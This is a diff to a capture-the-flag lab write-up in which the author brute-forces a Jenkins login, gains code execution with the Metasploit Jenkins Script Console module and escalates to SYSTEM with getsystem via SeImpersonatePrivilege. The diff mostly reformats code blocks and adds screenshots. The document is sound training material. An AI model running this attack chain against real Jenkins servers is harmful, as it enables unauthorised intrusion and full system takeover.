@@ -63,9 +63,9 @@ The objective was to identify exposed network services, discover a Jenkins CI se
 
 Performed a network scan against the target machine to identify open ports and running services.
 
-```bash
 nmap 10.0.0.187
-```
+
+<img width="948" height="570" alt="Screenshot 2026-11-23 174226" src="https://github.com/user-attachments/assets/d59893b5-75be-4adc-86e2-396cce6652be" />
 
 The scan identified a Windows host with the hostname KILLER.
 
@@ -86,9 +86,9 @@ The presence of Windows networking services and a web application provided poten
 
 Accessed the web application through the browser:
 
-```yaml
 http://10.0.0.187:8080
-```
+
+<img width="1280" height="708" alt="Screenshot 2026-11-23 173639" src="https://github.com/user-attachments/assets/7690370a-56ba-4e2d-a6e0-6810fb1f3c17" />
 
 The webpage displayed a Jenkins login interface.
 
@@ -102,9 +102,9 @@ Used FFUF to perform password auditing against the Jenkins login form.
 
 The authentication endpoint was:
 
-```yaml
 /j_spring_security_check
-```
+
+<img width="1274" height="568" alt="Screenshot 2026-11-23 175409" src="https://github.com/user-attachments/assets/b7ae0fca-c1ca-4ac9-a85d-59b3bd204737" />
 
 The testing process used:
 
@@ -135,9 +135,9 @@ With valid credentials available, searched the Metasploit Framework for Jenkins-
 
 Identified the following module:
 
-```text
 exploit/multi/http/jenkins_script_console
-```
+
+<img width="1256" height="622" alt="Screenshot 2026-11-23 173401" src="https://github.com/user-attachments/assets/7ba88173-fb60-4f7b-88a4-f25870343afc" />
 
 This module targets the Jenkins Script Console functionality and enables Java code execution when authenticated access and the required conditions are available.
 
@@ -149,13 +149,13 @@ Configured the Jenkins Script Console module with the target information and dis
 
 **Target configuration:**
 
-```yaml
+<img width="1038" height="540" alt="Screenshot 2026-11-23 173547" src="https://github.com/user-attachments/assets/a3f2eab7-9ad1-49ef-9467-53d51f503b30" />
+
 Target IP: 10.0.0.187
 Target Port: 8080
 Username: admin
 Password: PassW0rd
 Module: exploit/multi/http/jenkins_script_console
-```
 
 During the initial attempt, the module did not connect successfully because the default port configuration was incorrect.
 
@@ -179,15 +179,13 @@ After successful exploitation, investigated the compromised system using Meterpr
 
 Checked the current user identity:
 
-```text
 getuid
-```
+
+<img width="862" height="376" alt="Screenshot 2026-11-23 173220" src="https://github.com/user-attachments/assets/e7f750f4-1b67-4ded-a138-ee0dc466e09d" />
 
 **Output:**
 
-```text
 KILLER\goblin
-```
 
 The Meterpreter session was running under the `goblin` account.
 
@@ -199,9 +197,7 @@ Used Meterpreter to collect information about the compromised system.
 
 Executed:
 
-```text
 sysinfo
-```
 
 **System Information:**
 
@@ -222,28 +218,22 @@ Investigated the privileges associated with the compromised `goblin` account.
 
 Executed:
 
-```text
 getprivs
-```
 
 The output revealed several enabled process privileges.
 
 **Important privileges identified:**
 
-```text
 SeChangeNotifyPrivilege
 SeCreateGlobalPrivilege
 SeImpersonatePrivilege
 SeIncreaseWorkingSetPrivilege
-```
 
 **Important Finding:**
 
 The `goblin` account possessed:
 
-```text
 SeImpersonatePrivilege
-```
 
 This privilege can create opportunities for Windows privilege escalation through impersonation-based techniques.
 
@@ -253,9 +243,9 @@ It was identified as the primary privilege escalation opportunity in this lab.
 
 Used Meterpreter's built-in `getsystem` command to attempt privilege escalation.
 
-```text
 getsystem
-```
+
+<img width="620" height="274" alt="Screenshot 2026-11-23 172726" src="https://github.com/user-attachments/assets/9f071842-e79c-40c6-a4c6-b743ddfebb79" />
 
 The command successfully escalated privileges using:
 
@@ -269,15 +259,11 @@ The successful execution demonstrated the security impact of the SeImpersonatePr
 
 After privilege escalation, verified the current user identity.
 
-```text
 getuid
-```
 
 **Output:**
 
-```text
 NT AUTHORITY\SYSTEM
-```
 
 The output confirmed successful privilege escalation.
 
@@ -291,10 +277,10 @@ After obtaining SYSTEM access, opened a Windows shell to investigate the filesys
 
 Navigated to the Users directory:
 
-```cmd
 cd C:\Users
 dir
-```
+
+<img width="1280" height="682" alt="Screenshot 2026-11-23 173121" src="https://github.com/user-attachments/assets/fb0e7b3f-eaed-4e49-a711-6492ec875348" />
 
 Identified the following user profiles:
 
@@ -306,10 +292,8 @@ Further investigation revealed a flag file in the Administrator user's Desktop d
 
 Navigated to:
 
-```cmd
 cd C:\Users\Administrator\Desktop
 dir
-```
 
 The directory contained:
 
@@ -321,15 +305,13 @@ flag.txt
 
 Read the contents of the flag file using the Windows `type` command.
 
-```cmd
 type flag.txt
-```
+
+<img width="318" height="62" alt="Screenshot 2026-11-23 173054" src="https://github.com/user-attachments/assets/accdaad7-afa2-4463-835d-d9a6328b7107" />
 
 **Final Flag:**
 
-```text
 d24a95e23d8f707140620cb86645e311
-```
 
 Successfully retrieved the final flag from the Administrator user's Desktop directory.
 
